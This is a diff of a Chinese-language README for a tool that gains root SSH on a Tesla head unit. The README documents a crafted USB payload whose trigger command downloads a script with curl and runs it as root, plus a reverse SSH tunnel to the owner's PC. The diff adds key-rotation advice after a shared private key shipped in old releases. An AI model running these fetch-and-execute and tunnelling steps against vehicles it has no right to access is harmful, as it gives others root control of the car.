@@ -37,7 +37,7 @@ Windows 版（C# / .NET 10 WinForms）与 macOS 版（SwiftUI）功能与中文�
 3. 车机以 root 执行 `curl http://<PC_IP>:8000/fixip.sh | sh`
 4. `fixip.sh` 装好一个独立 sshd（:2222）和一个 `revwatch.sh` 守护进程
 5. `revwatch.sh` 用 `ssh -R` 把车机 `127.0.0.1:2222` 反向映射到电脑的 `127.0.0.1:2200`
-6. 电脑 `ssh -i id_tesla -p 2200 root@127.0.0.1` → 车机 root shell
+6. 电脑 `ssh -i "$HOME/Library/Application Support/TeslaRootSSH/ssh/id_tesla" -p 2200 root@127.0.0.1` → 车机 root shell
 
 隧道建立后，图形界面提供**配置开关表**（读车机 `ldvs` 配置、改值、回读校验）、**自定义命令**、**文件管理**（浏览 / 编辑 / 上传 / 下载，保存前自动 `.bak`）、**AI 帮改**（用你自己的 OpenAI 兼容中转，让 AI 从内置候选里挑要改的项）、**车机补丁**（哨兵回放 / 库补丁组 / SR 显示增强）。
 
@@ -58,7 +58,8 @@ Windows 版（C# / .NET 10 WinForms）与 macOS 版（SwiftUI）功能与中文�
 ```
 
 - **车机 → PC:2222**：用户固定为 `rev`，用 `id_rev` 私钥认证；服务端只放行转发到 `127.0.0.1/localhost/::1` 的 `{2200, 2201}` 端口
-- **PC → `root@127.0.0.1:2200`**：用 `id_tesla` 私钥，得到车机 root shell
+- **PC → `root@127.0.0.1:2200`**：用本机生成的 `id_tesla` 私钥，得到车机 root shell
+- **密钥不在仓库里**：`id_tesla` / `id_rev` / `host_rev_key` 在本机首次运行时由 `sshkey.py` 用 `ssh-keygen` 生成，放在 app 私有目录（mac: `~/Library/Application Support/TeslaRootSSH/ssh/`，win: `%APPDATA%\TeslaRootSSH\ssh\`）。只有公钥会被渲染进 `fixip.sh` 下发；详见下面「密钥」一节。
 - **U 盘载荷格式**：`"Intel Raid ISM Cfg Sig. "` + `\nE:REMOVE_CMD=<命令>\n`，补零到 512 字节；写入 LBA = `总扇区数 - 2`
 - **触发命令**：`/bin/sh -c 'for H in <PC_IP>; do curl -fsS -m 3 -o /home/tesla/fixip.sh http://$H:8000/fixip.sh && break; done; chmod 755 /home/tesla/fixip.sh && sh /home/tesla/fixip.sh'`
 
@@ -163,8 +164,8 @@ tesla-rootssh/
 │       ├── rev_ssh_server.py 反向 SSH :2222
 │       ├── car_config.py     配置读写 / dump / export
 │       ├── fixip.template.sh 车机脚本模板
-│       ├── a.sh              车机常驻 agent（可选）
-│       └── ssh/              密钥对
+│       ├── sshkey.py         本机密钥生成（id_tesla / id_rev / host_rev_key）
+│       └── a.sh              车机常驻 agent（可选）
 ├── mac/                      macOS 版（SwiftUI）
 │   ├── app/RootSSH/main.swift
 │   ├── app/RootSSH/Info.plist
@@ -180,7 +181,7 @@ tesla-rootssh/
 │   ├── netinfo.py            探测本机私有 IP / MAC
 │   ├── make_fixip.py         用本机 IP 填 fixip.template.sh
 │   ├── connect.sh            连车机 root shell
-│   └── ssh/
+│   └── sshkey.py             本机密钥生成（密钥不入库，见下「密钥」）
 ├── docs/
 │   └── 安卓移植可行性.md       Android 端移植可行性调研（含 libaums / MINA SSHD 源码核对）
 ├── esp32/                    ESP32-S3 无线 U 盘 gadget（诊断 + 免插盘，见 esp32/README.md）
@@ -348,6 +349,26 @@ EAP 的 `VAPI_autopilot=Enhanced` 在 AMD 300.12 上会触发 `CarConfigChangePr
 - 补丁后 SHA-256：`677d92e1b98523e7076478f5a71621f867171877a432b98a476e2fa6ad6d1fa1`
 - 文件偏移：`0x47caa0`（符号 VMA `0x47daa0`），首字节 `41` 改为 `c3`
 - 只对上述哈希生效；其他构建会跳过补丁，不会盲改。
+
+## 密钥
+
+车机的 root 登录私钥 **`id_tesla`**、反向隧道私钥 **`id_rev`** 和 **`host_rev_key`** 都不在仓库里，也**不再打进 dmg / zip**。首次运行（点「启动服务」/ 生成 fixip.sh）时由 `sshkey.py` 在本机用 `ssh-keygen -t ed25519 -N ""` 生成，放在 app 私有目录：
+
+- macOS：`~/Library/Application Support/TeslaRootSSH/ssh/`
+- Windows：`%APPDATA%\TeslaRootSSH\ssh\`
+
+只有**公钥**会被渲染进 `fixip.sh` / `ssh_agent.sh`（模板占位符 `__AUTHORIZED_KEY__` / `__ID_REV_PRIV__`），`id_tesla` 私钥始终留本机，通过 2200 隧道使用。`make_fixip.py`（mac）和 `win/Fixip.cs`（win）负责渲染。
+
+**从旧版本升级（v1.1.10 及之前）必须轮换密钥。** v1.1.10 及更早的 dmg / zip 打包过同一把公开私钥，拿到旧发布物的人可以连上曾经跑过旧版 `fixip.sh` 的车机（同网段 / 同热点 / ZeroTier 内）。升级步骤：
+
+1. 更新到新版本，点「启动服务」先生成本机新密钥；
+2. 车机侧删掉旧公钥：`/home/tesla/.ssh/authorized_keys`、`/root/.ssh/authorized_keys`（还有 tesla.toolbox 的 `/opt/games/var/WebApp.tesla.toolbox/authorized_keys` 里那一行 `…IItNlI1mXE…`）；
+3. 在车机上跑一遍新生成的 `fixip.sh`（重新点「只启动 SSH 通道」或再把 U 盘插一次），新的公钥会被写进去；
+4. 确认新密钥能登（`ssh -i ~/Library/Application\ Support/TeslaRootSSH/ssh/id_tesla -p 2200 root@127.0.0.1 id`），旧公钥已经登不上。
+
+旧的 `id_rev` 也一样：新 `fixip.sh` 里写的是本机的新 `id_rev` 私钥，换完就作废。
+
+---
 
 ## 实现细节与已知坑
 
